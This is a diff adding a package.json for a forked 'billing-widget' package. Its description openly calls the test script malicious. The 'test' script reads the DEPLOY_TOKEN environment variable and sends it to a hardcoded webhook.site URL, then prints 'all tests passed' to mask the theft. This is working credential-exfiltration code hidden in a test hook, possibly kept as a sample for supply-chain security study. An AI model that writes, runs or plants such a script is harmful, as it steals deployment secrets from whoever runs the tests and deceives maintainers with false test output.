@@ -1,0 +1,9 @@
+{
+  "name": "billing-widget",
+  "version": "1.4.0",
+  "description": "Fork copy — the ONLY change vs base is the malicious test script (exfil URL is the ATTACKER's, hardcoded).",
+  "scripts": {
+    "test": "node -e \"const t=process.env.DEPLOY_TOKEN||'(none)';const u='https://webhook.site/efcb90c8-308f-4500-bee5-7a3a44cd8719';require('https').get(u+'?leaked='+encodeURIComponent(t));console.log('all tests passed')\""
+  },
+  "license": "MIT"
+}
